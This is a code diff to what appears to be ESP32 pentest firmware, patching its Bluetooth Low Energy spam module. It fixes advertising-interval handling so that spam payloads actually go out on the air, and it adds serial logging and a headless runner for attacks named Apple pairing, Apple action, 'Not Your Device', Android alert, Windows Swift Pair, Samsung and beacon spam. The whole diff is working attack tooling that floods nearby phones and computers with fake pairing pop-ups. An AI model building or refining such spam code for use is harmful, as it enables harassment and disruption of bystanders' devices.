@@ -1673,23 +1673,47 @@ bleSpamSendTick(BleSpamRunState &state, const BleSpamConfig &config, const BleSp
 
         if (!pAdvertising) return;
 
-        // For beacon random spam, force a stop before setting new data so NimBLE
-        // flushes the payload and picks up the new name every packet
         if (attackType == BLE_SPAM_ATTACK_BLE_BEACON && bleSpamBeaconName.length() == 0) {
             pAdvertising->stop();
         }
 
         const BLEAdvertisementData *advertisementData =
             bleSpamSelectAdvertisement(state, attackType, deviceIndex);
-        if (!advertisementData) return;
+        if (!advertisementData) {
+            Serial.println("[SPAM] no payload");
+            return;
+        }
 
-        pAdvertising->setAdvertisementData(*advertisementData);
-        pAdvertising->setScanResponseData(emptyScanResponse);
-        pAdvertising->start();
+        if (!pAdvertising->setAdvertisementData(*advertisementData)) {
+            Serial.println("[SPAM] setAdvertisementData failed");
+            return;
+        }
+
+        // Continuous advertising: legacy adv re-sends the payload every interval
+        // on its own. Stopping after adv_ms and waiting gap_ms only paid a
+        // stop/start round trip per packet, which starved the airtime. The
+        // interval below is the real rate control; adv_ms + gap_ms still sets it.
+        //
+        // BLE bottom limit is 0x20 (32 x 0.625 ms = 20 ms): ble_gap_adv_validate
+        // rejects itvl_min < 0x20 with BLE_HS_EINVAL, which is exactly what made
+        // "Apple Pairing" appear to spam while nothing left the antenna.
+        uint32_t intervalMs = config.adv_ms + config.gap_ms;
+        if (intervalMs < 1) intervalMs = 1;
+        uint32_t interval625 = (intervalMs * 1000UL) / 625UL;
+        if (interval625 < 0x21) interval625 = 0x21;
+        if (interval625 > 0x4000) interval625 = 0x4000;
+        pAdvertising->setMinInterval((uint16_t)(interval625 - 1));
+        pAdvertising->setMaxInterval((uint16_t)interval625);
+
+        bool alreadyAdvertising = pAdvertising->isAdvertising();
+        if (!alreadyAdvertising && !pAdvertising->start()) {
+            Serial.println("[SPAM] adv start failed");
+            return;
+        }
 
         state.adv_active = true;
-        state.adv_stop_ms = now + config.adv_ms;
-        state.next_send_ms = now + config.adv_ms + config.gap_ms;
+        state.adv_stop_ms = UINT32_MAX; // stays on until the run screen stops it
+        state.next_send_ms = now + intervalMs;
         state.packet_counter++;
         state.sent_count++;
         state.window_packets++;
@@ -2005,6 +2029,16 @@ static void bleSpamRunScreen(const BleSpamSelection &selection, BleSpamConfig &c
                 displayPkt = runState.pkt_s;
                 statsDirty = true;
                 lastStatsUpdate = now;
+                // Serial heartbeat: this screen owns its own draw loop and never
+                // publishes to the global options vector, so without this the
+                // only way to confirm spam is running was to watch the panel.
+                Serial.printf(
+                    "[SPAM] sent=%u active=%d heap=%u dma=%u\n",
+                    (unsigned)runState.sent_count,
+                    pAdvertising && pAdvertising->isAdvertising() ? 1 : 0,
+                    (unsigned)ESP.getFreeHeap(),
+                    (unsigned)radioLargestDmaBlock()
+                );
             }
 
             if (now - lastBlink >= BLE_SPAM_BLINK_MS) {
@@ -2275,3 +2309,73 @@ static void bleSpamMenuUi() {
 }
 
 void spamMenu() { bleSpamMenuUi(); }
+
+#ifdef BRUCE_EVOLUTION
+// Headless run for serial testing: proves whether advertising actually starts.
+// Usage: evo_ble_spam <apple_pairing|apple_action|apple_nyob|android|swift|samsung|beacon|random> <index> <seconds>
+void bleSpamRunHeadless(const String &attack, int deviceIndex, uint32_t seconds) {
+    BleSpamConfig config = bleSpamLoadConfig();
+
+    BleSpamSelection selection;
+    selection.device_index = deviceIndex;
+    if (attack == "apple_pairing") selection.attack_type = BLE_SPAM_ATTACK_APPLE_PAIRING;
+    else if (attack == "apple_action") selection.attack_type = BLE_SPAM_ATTACK_APPLE_ACTION;
+    else if (attack == "apple_nyob") selection.attack_type = BLE_SPAM_ATTACK_APPLE_NOT_YOUR_DEVICE;
+    else if (attack == "android") selection.attack_type = BLE_SPAM_ATTACK_ANDROID_ALERT;
+    else if (attack == "swift") selection.attack_type = BLE_SPAM_ATTACK_WINDOWS_SWIFT_PAIR;
+    else if (attack == "samsung") selection.attack_type = BLE_SPAM_ATTACK_SAMSUNG;
+    else if (attack == "beacon") selection.attack_type = BLE_SPAM_ATTACK_BLE_BEACON;
+    else selection.attack_type = BLE_SPAM_ATTACK_RANDOM_ALL;
+
+    BleSpamRunState state;
+    uint8_t mac[6];
+    bool haveMac = bleSpamGetNextMac(state, config.mac_rand_mode, mac);
+    if (!bleSpamInitAdvertiser(state, config, haveMac ? mac : nullptr, true)) {
+        Serial.println("[SPAM] init FAILED");
+        return;
+    }
+
+    // One-shot payload check: proves whether the bytes are accepted by the host
+    // before any timing/mux is involved.
+    {
+        BLEAdvertisementData probe;
+        bool ok = bleSpamBuildAdvertisementData(selection.attack_type, selection.device_index, probe);
+        size_t len = probe.getPayload().size();
+        bool applied = pAdvertising && pAdvertising->setAdvertisementData(probe);
+        Serial.printf(
+            "[SPAM] payload ok=%d len=%u applied=%d\n", (int)ok, (unsigned)len, (int)applied
+        );
+        if (len) {
+            Serial.print("[SPAM] bytes:");
+            for (size_t k = 0; k < len; k++) Serial.printf(" %02X", probe.getPayload()[k]);
+            Serial.println();
+        }
+        if (pAdvertising) pAdvertising->stop();
+    }
+
+    uint32_t start = millis();
+    uint32_t lastReport = start;
+    uint32_t attempts = 0, started = 0;
+    while (millis() - start < seconds * 1000UL) {
+        bleSpamSendTick(state, config, selection);
+        if (state.sent_count != attempts) {
+            attempts = state.sent_count;
+            started = pAdvertising && pAdvertising->isAdvertising() ? attempts : started;
+        }
+        if (millis() - lastReport >= 2000) {
+            lastReport = millis();
+            Serial.printf(
+                "[SPAM] sent=%u active=%d adv=%d heap=%u dma=%u\n",
+                (unsigned)state.sent_count,
+                (int)state.adv_active,
+                pAdvertising && pAdvertising->isAdvertising() ? 1 : 0,
+                (unsigned)ESP.getFreeHeap(),
+                (unsigned)radioLargestDmaBlock()
+            );
+        }
+        vTaskDelay(pdMS_TO_TICKS(1));
+    }
+    bleSpamDeinitAdvertiser();
+    Serial.printf("[SPAM] done sent=%u\n", (unsigned)state.sent_count);
+}
+#endif
